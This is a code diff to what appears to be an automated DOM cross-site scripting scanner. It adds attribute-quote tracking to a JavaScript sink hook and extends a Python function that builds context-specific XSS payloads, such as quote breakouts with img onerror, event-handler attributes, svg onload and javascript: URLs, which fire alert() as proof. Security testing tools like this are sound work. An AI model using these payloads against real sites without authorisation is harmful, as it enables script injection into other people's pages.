@@ -241,11 +241,32 @@ HOOK_JS = r"""
     const s = has(v);
     if (s === null) return;
     try {
-      const i = s.indexOf(PFX);
-      const r = {sink: sink, val: s.slice(Math.max(0, i - 120), i + 160), pos: i,
-                 lead: s.slice(0, i).trim().length, ph: window.__xdphase || 'auto'};
-      window.__xt.push(r);
-      try { console.debug('__xt:' + JSON.stringify(r)); } catch (e) {}
+      const kinds = {};
+      let i = s.indexOf(PFX);
+      let n = 0;
+      while (i >= 0 && n < 5) {
+        const kd = s.charAt(i + PFX.length);
+        if (!kinds[kd]) {
+          kinds[kd] = 1;
+          n++;
+          const r = {sink: sink, val: s.slice(Math.max(0, i - 120), i + 160), pos: i,
+                     lead: s.slice(0, i).trim().length, ph: window.__xdphase || 'auto'};
+          const lt = s.lastIndexOf('<', i);
+          if (lt >= 0 && lt > s.lastIndexOf('>', i)) {
+            let q = '';
+            for (let j = lt; j < i; j++) {
+              const ch = s.charAt(j);
+              if (q) { if (ch === q) q = ''; }
+              else if (ch === '"' || ch === "'") q = ch;
+            }
+            r.aq = q;
+          }
+          if (n > 1) r.x = 1;
+          window.__xt.push(r);
+          try { console.debug('__xt:' + JSON.stringify(r)); } catch (e) {}
+        }
+        i = s.indexOf(PFX, i + PFX.length);
+      }
     } catch (e) {}
   };
   const wrapSetter = (proto, prop, name) => {
@@ -1333,7 +1354,12 @@ def selector_error(sink, snippet):
     return sink == "pageerror" and SELECTOR_ERROR in (snippet or "")
 
 
-def exploit_payloads(sink, snippet, canary, m):
+def attr_only(q, a):
+    return "%sonmouseover=%s%s%sonfocus=%s%s%sonclick=%s%s%sautofocus/x=%s" % (
+        q, q, a, q, q, a, q, q, a, q, q)
+
+
+def exploit_payloads(sink, snippet, canary, m, aq=None):
     a = "alert(/%s/.source)" % m
     if selector_error(sink, snippet):
         return ["<img src=x onerror=%s>" % a, "<svg onload=%s>" % a]
@@ -1365,12 +1391,16 @@ def exploit_payloads(sink, snippet, canary, m):
     pre = snippet[:i] if i >= 0 else ""
     lt = pre.rfind("<")
     gt = pre.rfind(">")
+    if aq in ('"', "'") and not lt > gt:
+        out.insert(0, attr_only(aq, a))
+        out.insert(0, "%s><img src=x onerror=%s>" % (aq, a))
     if lt > gt:
         seg = pre[lt:]
-        if seg.count('"') % 2 == 1:
-            out.insert(0, '"><img src=x onerror=%s>' % a)
-        elif seg.count("'") % 2 == 1:
-            out.insert(0, "'><img src=x onerror=%s>" % a)
+        q = aq if aq in ('"', "'") else (
+            '"' if seg.count('"') % 2 == 1 else ("'" if seg.count("'") % 2 == 1 else ""))
+        if q:
+            out.insert(0, attr_only(q, a))
+            out.insert(0, "%s><img src=x onerror=%s>" % (q, a))
         if re.search(r"(?:href|src|action|formaction)\s*=\s*[\"']?$", seg, re.IGNORECASE):
             out.insert(0, "javascript:%s" % a)
         if re.match(r"<script\b", seg, re.IGNORECASE):
@@ -1466,6 +1496,7 @@ TRAV_PREFIX_RE = re.compile(r"^(?:\.{0,2}/)?(?:[\w\-.]+/)*$")
 def hits_from(plan, recs, nav_urls, errors, target):
     hits = []
     seen = set()
+    placed = {}
     for r in recs:
         sink = r.get("sink") or ""
         val = r.get("val") or ""
@@ -1495,13 +1526,24 @@ def hits_from(plan, recs, nav_urls, errors, target):
         groups = {}
         for pos, c, src in found:
             groups.setdefault(src[0], (pos, c, src))
+        anchor = min(r.get("pos") or 0, 120)
+        if r.get("x"):
+            groups = {g: v for g, v in groups.items() if v[0] == anchor}
         for pos, c, src in sorted(groups.values()):
             k = (sink, src)
+            aq = r.get("aq") if pos == anchor else None
             if k in seen:
+                old = placed.get(k)
+                if aq and old is not None and not old.get("aq"):
+                    old.update({"aq": aq, "snippet": val, "canary": c})
                 continue
             seen.add(k)
-            hits.append({"sink": sink, "source": src, "snippet": val, "canary": c,
-                         "phase": r.get("ph") or "auto"})
+            hit = {"sink": sink, "source": src, "snippet": val, "canary": c,
+                   "phase": r.get("ph") or "auto"}
+            if aq:
+                hit["aq"] = aq
+            placed[k] = hit
+            hits.append(hit)
     tbase = target.split("#")[0]
     for u in nav_urls or []:
         ub = u.split("#")[0]
